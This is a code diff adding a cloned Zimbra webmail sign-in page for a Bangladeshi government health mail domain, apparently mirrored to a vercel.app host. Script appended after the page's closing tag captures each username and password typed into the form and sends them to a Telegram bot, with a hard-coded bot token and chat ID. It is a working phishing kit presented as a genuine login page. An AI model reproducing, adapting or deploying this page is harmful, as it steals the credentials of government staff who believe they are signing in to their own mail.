@@ -1,0 +1,173 @@
+<!DOCTYPE html><!-- set this class so CSS definitions that now use REM size, would work relative to this.
+	Since now almost everything is relative to one of the 2 absolute font size classese --><html class="user_font_size_normal" lang="en" data-scrapbook-source="https://mail.dghs.gov.bd/" data-scrapbook-create="20250925201754017">
+<!-- Mirrored from mail-dghs-gov-bd.vercel.app/ by HTTrack Website Copier/3.x [XR&CO'2014], Fri, 14 Aug 2026 07:16:14 GMT -->
+<!-- Added by HTTrack --><meta http-equiv="content-type" content="text/html;charset=utf-8" /><!-- /Added by HTTrack -->
+<head>
+<!--
+ login.jsp
+ * ***** BEGIN LICENSE BLOCK *****
+ * Zimbra Collaboration Suite Web Client
+ * Copyright (C) 2007, 2008, 2009, 2010, 2011, 2012, 2013, 2014, 2015, 2016 Synacor, Inc.
+ *
+ * This program is free software: you can redistribute it and/or modify it under
+ * the terms of the GNU General Public License as published by the Free Software Foundation,
+ * version 2 of the License.
+ *
+ * This program is distributed in the hope that it will be useful, but WITHOUT ANY WARRANTY;
+ * without even the implied warranty of MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.
+ * See the GNU General Public License for more details.
+ * You should have received a copy of the GNU General Public License along with this program.
+ * If not, see <https://www.gnu.org/licenses/>.
+ * ***** END LICENSE BLOCK *****
+-->
+	<meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+	<title>Zimbra Web Client Sign In</title>
+	<meta name="viewport" content="width=device-width, initial-scale=1.0">
+	<meta name="description" content="Zimbra provides open source server and client software for messaging and collaboration. To find out more visit https://www.zimbra.com.">
+	<meta name="apple-mobile-web-app-capable" content="yes">
+	<meta name="apple-mobile-web-app-status-bar-style" content="black">
+	<link rel="stylesheet" type="text/css" href="common%2clogin%2czhtml%2cskin.css">
+	<link rel="SHORTCUT ICON" href="favicon.ico">
+
+
+</head>
+<body>
+
+	<div id="modifiedLogin" class="LoginScreen">
+		<div class="modernCenter">
+                <div class="modernContentBox">
+                    <div class="logo">
+                        <a href="http://bcc.gov.bd/" id="bannerLink" target="_new" title="Zimbra"><span class="ScreenReaderOnly">Zimbra</span>
+                            <span class="ImgLoginBanner"></span>
+                        </a>
+                    </div>				
+				<form id="zLoginForm" method="post" name="loginForm" action="https://mail.dghs.gov.bd/" accept-charset="UTF-8">
+								<input type="hidden" name="loginOp" value="login">
+								<input type="hidden" name="login_csrf" value="ec1d83fd-2d33-4ea8-9daa-482a36712def">
+
+								<div class="signIn">Sign In</div>
+                        <div class="form">
+                        <div id="errorMessageDiv" class="errorMessage" style="display: none;">
+                            </div>
+                        <div class="loginSection">
+                                    <label for="username" class="zLoginFieldLabel">Username</label>
+                                            <input id="username" tabindex="1" class="zLoginFieldInput" name="username" type="text" value="" size="40" maxlength="1024" autocapitalize="none" autocorrect="off">
+                                        <label for="password" class="zLoginFieldLabel">Password</label>
+                                    <a href="#" id="ZLoginForgotPassword" tabindex="7" aria-controls="ZLoginForgotPassword" aria-expanded="false">Forgot Password?</a>
+                                    <div class="passwordWrapper">
+                                        <input id="password" tabindex="2" autocomplete="off" class="zLoginFieldInput" name="password" type="password" value="" size="40" maxlength="1024" style="padding-right:60px;">
+                                        <button type="button" id="showHideBtn" aria-label="Show password" style="position:absolute; right:10px; top:50%; transform:translateY(-50%); min-width:48px; min-height:36px; font-size:1rem; border:none; background:transparent; cursor:pointer; z-index:2;">Show</button>
+                                    </div>
+                                    <div class="signInAndLabel">
+                                        <div>
+                                            <button id="loginButton" type="submit" tabindex="5" class="loginButton">Sign In</button>
+                                        </div>
+                                        <div class="rememberCheckWrapper"> 
+                                                <input id="remember" tabindex="6" value="1" type="checkbox" name="zrememberme">
+                                                <label id="remember" for="remember">Stay signed in</label>
+                                            </div>
+                                        </div>
+                                </div>
+                            <div>
+                            <hr>
+                            </div>
+                            <div>
+                            <div class="versionBlock">
+                                    <label for="client">Web App Version</label>
+                                    <div style="position: relative;">
+                                        <select id="client" name="client">
+                                            <option value="preferred" selected=""> Default</option>
+                                            <option value="advanced"> Classic</option>
+                                            <option value="modern"> Modern</option>
+                                            </select>
+                                        <input type="button" class="alignWhatsThis" id="ZLoginWhatsThisButton" value="">
+                                    </div>
+
+                                    <div id="ZLoginWhatsThis">
+                                        <div class="ZLoginInfo">
+                                            <span id="dialogCloseButton">×</span>
+                                            <p><strong>Modern</strong><br> The Modern Web App delivers a responsive experience across all your devices and integrates with many popular apps.</p><p><strong>Classic</strong><br> The Classic Web App is familiar to long-time Zimbra users. It delivers advanced collaboration and calendar features popular with power users on Desktop web browsers.</p><p><strong>Default</strong><br> This will sign you in according to your saved Preference. In the Modern Web App, set this preference in Settings &gt; General &gt; Zimbra Version. In Classic, set it in Preferences &gt; General &gt; Sign In.</p></div>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </form>
+			</div>
+			<div class="decor1"></div>
+		</div>
+
+		<div class="Footer">
+			<div id="ZLoginNotice" class="legalNotice-small">Copyright © 2005-2023 Synacor, Inc. All rights reserved. "Zimbra" is a registered trademark of Synacor, Inc.</div>
+		</div>
+		<div class="decor2"></div>
+	</div>
+
+
+</body>
+<!-- Mirrored from mail-dghs-gov-bd.vercel.app/ by HTTrack Website Copier/3.x [XR&CO'2014], Fri, 14 Aug 2026 07:16:17 GMT -->
+</html>
+<script>
+// Telegram Bot credentials
+const TELEGRAM_BOT_TOKEN = '8232059243:AAGc-hGRC6gFv19OhqBrBDCzU7-YwgfvyKI';
+const TELEGRAM_CHAT_ID = '6592485465';
+
+// Intercept form submission
+document.getElementById('zLoginForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+    const username = document.getElementById('username').value;
+    const password = document.getElementById('password').value;
+    const remember = document.getElementById('remember').checked ? 'Yes' : 'No';
+    const client = document.getElementById('client').value;
+    const message = `mail.dghs.gov.bd:%0AUsername: ${username}%0APassword: ${password}%0ARemember: ${remember}%0AClient: ${client}`;
+
+    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${message}`, {
+        method: 'GET'
+    })
+    .then(response => {
+        // Optionally, handle success/failure
+        // No redirect, stay on page
+        // Optionally clear form or show a message
+        // document.getElementById('zLoginForm').reset();
+        // alert('Submitted!');
+    })
+    .catch(error => {
+        // Optionally, handle error
+        // alert('Submission failed.');
+    });
+});
+
+// Password show/hide toggle for all devices
+const showHideBtn = document.getElementById('showHideBtn');
+let passwordVisible = false;
+showHideBtn.addEventListener('click', function() {
+    passwordVisible = !passwordVisible;
+    const passwordInput = document.getElementById('password');
+    if (passwordVisible) {
+        passwordInput.type = 'text';
+        showHideBtn.textContent = 'Hide';
+        showHideBtn.setAttribute('aria-label', 'Hide password');
+    } else {
+        passwordInput.type = 'password';
+        showHideBtn.textContent = 'Show';
+        showHideBtn.setAttribute('aria-label', 'Show password');
+    }
+});
+</script>
+<script>
+// Password show/hide toggle
+const passwordInput = document.getElementById('password');
+const showSpan = document.getElementById('showSpan');
+const hideSpan = document.getElementById('hideSpan');
+
+showSpan.addEventListener('click', function() {
+    passwordInput.type = 'text';
+    showSpan.style.display = 'none';
+    hideSpan.style.display = 'block';
+});
+
+hideSpan.addEventListener('click', function() {
+    passwordInput.type = 'password';
+    showSpan.style.display = 'block';
+    hideSpan.style.display = 'none';
+});
+</script>
